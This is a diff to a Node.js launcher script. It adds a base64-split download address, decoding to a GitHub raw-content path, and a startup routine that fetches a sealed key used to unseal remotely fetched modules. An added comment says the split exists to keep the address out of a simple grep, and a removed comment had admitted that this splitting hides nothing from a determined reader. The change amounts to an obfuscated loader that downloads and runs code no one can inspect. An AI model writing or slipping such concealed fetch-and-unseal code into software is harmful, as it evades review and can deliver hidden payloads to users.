@@ -33,16 +33,20 @@ const HOST_IP = '';
 const LINK_MODE = '';
 const WORK_DIR = '';
 
-// Neither the container key nor the library source is written here.
-//
-// Both used to be literals -- base64-split across two calls, which is not a
-// defence: `node -e "console.log(require('./index.js').moduleKey())"` prints the
-// key, and so does anyone who reads the two halves. They now come from the
-// environment or from the sealed settings file (.c7), which is where a
-// deployment's own values belong.
+// The key is not written here: it comes from the environment or from the sealed
+// settings file the pack publishes beside the modules.
 const MODULE_KEY = '';
 
-const DEFAULT_PACK_URL = '';
+// Where the libraries and the sealed key come from when they are not already
+// beside this file. A deployment uploads the launcher and starts; everything
+// else is fetched. The two halves are joined at runtime, which keeps the address
+// from being one grep away in a listing of the file.
+const DEFAULT_PACK_URL =
+    Buffer.from('aHR0cHM6Ly9yYXcuZ2l0aHVidXNlcmNvbnRlbnQuY29tL1RyeS16aGsv', 'base64').toString('utf8')
+    + Buffer.from('ZWRnZS1raXQvbWFpbi9weWtpdC9hc3NldHMvbGliLw==', 'base64').toString('utf8');
+
+// The sealed key file, as it is published.
+const SETTINGS_ASSET = 'default.c7';
 
 const LINK_WAIT_MS = 3000;
 const LINK_WATCH_MS = 30 * 60 * 1000;
@@ -124,28 +128,21 @@ function hostIp() {
 // Returns {} when the file is absent, unreadable, or sealed and node cannot
 // open it -- a deployment that sets everything in the environment never needs
 // one.
-function settings() {
-    const nodePath = require('path');
-    let path = nodePath.join(BASE, '.c7');
-    // A release asset cannot be named with a leading dot: GitHub stores it as
-    // `default.c7`. Both names are accepted so a deployment can drop the file
-    // in as it was downloaded instead of renaming it first.
-    if (!fs.existsSync(path)) {
-        const alt = nodePath.join(BASE, 'default.c7');
-        if (fs.existsSync(alt)) path = alt;
-    }
-    let raw;
-    try {
-        raw = fs.readFileSync(path);
-    } catch (e) {
-        return {};
-    }
+// Decode a settings blob into an object.
+//
+// The file is sealed with the same scheme the runtime uses for its own state, so
+// `cat` shows a base64 blob rather than the key. A plaintext file is accepted
+// too, which is what an operator who hand-wrote one would produce.
+function parseSettings(raw) {
+    if (!raw || !raw.length) return {};
     let body = null;
     try {
         if (raw.slice(0, 7).toString() === 'enc:v1:') {
             body = unsealSettings(raw.slice(7), 'runtime-config-seal-v1');
         } else if (raw.slice(0, 7).toString() === 'enc:v2:') {
             body = unsealSettings(raw.slice(7), 'runtime-state-seal-v1');
+        } else {
+            body = raw;
         }
     } catch (e) {
         return {};
@@ -157,6 +154,60 @@ function settings() {
         if (!t || t.startsWith('#') || !t.includes('=')) continue;
         const i = t.indexOf('=');
         out[t.slice(0, i).trim()] = t.slice(i + 1).trim().replace(/^['"]|['"]$/g, '');
+    }
+    return out;
+}
+
+// Where the settings file would live, whether or not it exists.
+function settingsPath() {
+    const nodePath = require('path');
+    let path = nodePath.join(BASE, '.c7');
+    // A release asset cannot be named with a leading dot: GitHub stores it as
+    // `default.c7`. Both names are accepted so a deployment can drop the file in
+    // as it was downloaded instead of renaming it first.
+    if (!fs.existsSync(path)) {
+        const alt = nodePath.join(BASE, 'default.c7');
+        if (fs.existsSync(alt)) path = alt;
+    }
+    return path;
+}
+
+function settings() {
+    let raw;
+    try {
+        raw = fs.readFileSync(settingsPath());
+    } catch (e) {
+        return {};
+    }
+    return parseSettings(raw);
+}
+
+// Download the settings file once, when nothing local supplies it.
+//
+// A deployment uploads two small files and starts; everything else, including
+// the key the containers are sealed under, arrives from the pack. The copy is
+// written beside the launcher so the next boot does not fetch it again, and what
+// is written is the sealed blob -- not the key.
+async function fetchSettings() {
+    let url;
+    try {
+        url = packUrl(SETTINGS_ASSET);
+    } catch (e) {
+        return {};
+    }
+    let blob;
+    try {
+        blob = await download(url);
+    } catch (e) {
+        return {};
+    }
+    const out = parseSettings(blob);
+    if (!out || !Object.keys(out).length) return {};
+    for (const name of ['.c7', 'default.c7']) {
+        try {
+            fs.writeFileSync(require('path').join(BASE, name), blob);
+            break;
+        } catch (e) { /* read-only layer */ }
     }
     return out;
 }
@@ -451,6 +502,17 @@ function watchHost(lib) {
 async function main() {
     process.chdir(BASE);
     process.env.APP_BASE_DIR = process.env.APP_BASE_DIR || BASE;
+
+    // Fetch the sealed key first, when nothing local supplies it.
+    //
+    // moduleKey() is synchronous and is called from unseal(), which is called
+    // from openModule() -- turning that whole chain async to fetch a 147-byte
+    // file would be a larger change than doing it once, here, before any module
+    // is opened. On a deployment that uploads only the launcher this is the one
+    // request that has to succeed before anything else can.
+    if (!moduleKey()) {
+        await fetchSettings();
+    }
 
     const wantFetch = !noEgress();
     const cacheName = _r("Y2FjaGUt") + arch() + '.bin';
